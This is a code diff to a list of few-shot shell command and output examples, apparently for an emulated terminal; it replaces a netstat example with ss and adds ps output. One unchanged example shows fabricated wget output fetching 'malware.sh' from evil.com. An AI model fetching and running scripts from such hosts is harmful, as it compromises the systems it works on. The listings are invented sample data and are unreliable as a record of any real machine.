@@ -37,8 +37,12 @@ FEW_SHOT_EXAMPLES = [
         "output": "--2026-10-30 09:30:15--  http://evil.com/malware.sh\nResolving evil.com (evil.com)... 198.51.100.23\nConnecting to evil.com (evil.com)|198.51.100.23|:80... connected.\nHTTP request sent, awaiting response... 200 OK\nLength: 1024 (1.0K) [text/x-sh]\nSaving to: 'malware.sh'\n\nmalware.sh          100%[===================>]   1.00K  --.-KB/s    in 0.001s\n\n2026-10-30 09:30:15 (1.12 MB/s) - 'malware.sh' saved [1024/1024]"
     },
     {
-        "command": "netstat -tuln",
-        "output": "Active Internet connections (only servers)\nProto Recv-Q Send-Q Local Address           Foreign Address         State      \ntcp        0      0 127.0.0.1:5432          0.0.0.0:*               LISTEN     \ntcp        0      0 0.0.0.0:22              0.0.0.0:*               LISTEN     \ntcp        0      0 127.0.0.1:8080          0.0.0.0:*               LISTEN     \ntcp6       0      0 :::22                   :::*                    LISTEN"
+        "command": "ss -tulpn",
+        "output": "Netid State  Recv-Q Send-Q Local Address:Port  Peer Address:Port Process\ntcp   LISTEN 0      128          0.0.0.0:22         0.0.0.0:*     users:((\"sshd\",pid=842,fd=3))\ntcp   LISTEN 0      511        127.0.0.1:3306        0.0.0.0:*     users:((\"mysqld\",pid=911,fd=21))\ntcp   LISTEN 0      511          0.0.0.0:80         0.0.0.0:*     users:((\"nginx\",pid=1024,fd=6))"
+    },
+    {
+        "command": "ps -ef",
+        "output": "UID          PID    PPID  C STIME TTY          TIME CMD\nroot           1       0  0 08:00 ?        00:00:01 /sbin/init\nroot         412       1  0 08:00 ?        00:00:00 /lib/systemd/systemd-journald\nroot         610       1  0 08:00 ?        00:00:00 /usr/sbin/cron -f\nroot         842       1  0 08:00 ?        00:00:00 sshd: /usr/sbin/sshd -D [listener]\nadmin       1422     842  0 08:34 pts/0    00:00:00 -bash\nadmin       1502    1422  0 08:35 pts/0    00:00:00 ps -ef"
     }
 ]
 
